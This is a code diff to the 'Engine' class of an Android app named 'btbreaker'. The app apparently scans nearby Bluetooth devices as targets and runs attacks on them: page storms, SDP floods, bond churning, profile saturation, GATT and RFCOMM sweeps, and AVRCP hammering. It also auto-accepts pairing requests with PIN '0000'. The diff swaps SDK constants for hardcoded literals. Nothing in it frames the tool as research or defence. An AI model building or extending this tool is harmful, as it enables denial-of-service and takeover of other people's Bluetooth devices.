@@ -3,7 +3,6 @@ package com.venice.btbreaker
 import android.annotation.SuppressLint
 import android.bluetooth.BluetoothDevice
 import android.bluetooth.BluetoothManager
-import android.bluetooth.BluetoothProfile
 import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
@@ -32,6 +31,21 @@ class Engine(
     private val haptic: (Boolean) -> Unit
 ) {
 
+    companion object {
+        private const val ACTION_BOND_CHANGED = "android.bluetooth.device.action.BOND_STATE_CHANGED"
+        private const val ACTION_PAIRING = "android.bluetooth.device.action.PAIRING_REQUEST"
+        private const val EXTRA_BOND_STATE = "android.bluetooth.device.extra.BOND_STATE"
+        private const val EXTRA_PAIRING_VARIANT = "android.bluetooth.device.extra.PAIRING_VARIANT"
+        private const val STATE_NONE = 10
+        private const val STATE_BONDING = 11
+        private const val STATE_BONDED = 12
+        private const val VARIANT_PIN = 0
+        private const val VARIANT_CONSENT = 3
+        private const val P_HEADSET = 1
+        private const val P_A2DP = 2
+        private const val P_HID = 4
+    }
+
     private val worker = RadioWorker()
     private val radio = RadioCtl(ctx)
     private val takeover = Takeover(ctx)
@@ -40,7 +54,6 @@ class Engine(
 
     private val priors = Priors(store.load().priors)
 
-    /** Guards every map/list below — scan callbacks arrive on two threads. */
     private val guard = Any()
     private val targets = LinkedHashMap<String, Target>()
     private val sessions = HashMap<String, Session>()
@@ -67,16 +80,16 @@ class Engine(
             when (i.action) {
                 BluetoothDevice.ACTION_ACL_DISCONNECTED -> onDown(d.address)
                 BluetoothDevice.ACTION_ACL_CONNECTED -> mutate(d.address) { it.copy(connected = true) }
-                BluetoothDevice.ACTION_BOND_STATE_CHANGED -> {
-                    val s = i.getIntExtra(BluetoothDevice.EXTRA_BOND_STATE, BluetoothDevice.BOND_NONE)
+                ACTION_BOND_CHANGED -> {
+                    val s = i.getIntExtra(EXTRA_BOND_STATE, STATE_NONE)
                     mutate(d.address) {
                         it.copy(
-                            bonded = s == BluetoothDevice.BOND_BONDED,
-                            pairable = it.pairable || s == BluetoothDevice.BOND_BONDING
+                            bonded = s == STATE_BONDED,
+                            pairable = it.pairable || s == STATE_BONDING
                         )
                     }
                 }
-                BluetoothDevice.ACTION_PAIRING_REQUEST -> autoAccept(d, i)
+                ACTION_PAIRING -> autoAccept(d, i)
             }
         }
     }
@@ -101,8 +114,8 @@ class Engine(
         ContextCompat.registerReceiver(ctx, rx, IntentFilter().apply {
             addAction(BluetoothDevice.ACTION_ACL_CONNECTED)
             addAction(BluetoothDevice.ACTION_ACL_DISCONNECTED)
-            addAction(BluetoothDevice.ACTION_BOND_STATE_CHANGED)
-            addAction(BluetoothDevice.ACTION_PAIRING_REQUEST)
+            addAction(ACTION_BOND_CHANGED)
+            addAction(ACTION_PAIRING)
         }, ContextCompat.RECEIVER_NOT_EXPORTED)
 
         val s = CoroutineScope(SupervisorJob())
@@ -172,7 +185,7 @@ class Engine(
                 appearance ?: prev?.appearance, history, tx, prev?.pairable ?: false
             ).copy(
                 transport = transport,
-                bonded = runCatching { d.bondState == BluetoothDevice.BOND_BONDED }.getOrDefault(false),
+                bonded = runCatching { d.bondState == STATE_BONDED }.getOrDefault(false),
                 firstSeen = prev?.firstSeen ?: now,
                 lastSeen = now,
                 onWatchlist = watchlist.contains(mac),
@@ -197,10 +210,10 @@ class Engine(
     }
 
     private fun autoAccept(d: BluetoothDevice, i: Intent) {
-        val variant = i.getIntExtra(BluetoothDevice.EXTRA_PAIRING_VARIANT, -1)
-        if (variant == BluetoothDevice.PAIRING_VARIANT_CONSENT) {
+        val variant = i.getIntExtra(EXTRA_PAIRING_VARIANT, -1)
+        if (variant == VARIANT_CONSENT) {
             runCatching { d.setPairingConfirmation(true) }
-        } else if (variant == BluetoothDevice.PAIRING_VARIANT_PIN) {
+        } else if (variant == VARIANT_PIN) {
             runCatching { d.setPin("0000".toByteArray()) }
             runCatching { d.setPairingConfirmation(true) }
         }
@@ -332,9 +345,8 @@ class Engine(
                 Vector.PAGE -> takeover.pageStorm(d, worker)
                 Vector.SDP -> takeover.sdpFlood(d, worker)
                 Vector.BOND -> takeover.bondChurn(d, worker, settings.bondCycles)
-                Vector.SLOT -> takeover.saturate(d, worker,
-                    listOf(BluetoothProfile.HEADSET, BluetoothProfile.A2DP))
-                Vector.HID -> takeover.saturate(d, worker, listOf(BluetoothProfile.HID_HOST))
+                Vector.SLOT -> takeover.saturate(d, worker, listOf(P_HEADSET, P_A2DP))
+                Vector.HID -> takeover.saturate(d, worker, listOf(P_HID))
                 Vector.GATT -> takeover.gattProbe(d, worker)
                 Vector.RFCOMM -> takeover.rfcommSweep(d, worker)
                 Vector.AVRCP -> takeover.avrcpHammer(d)
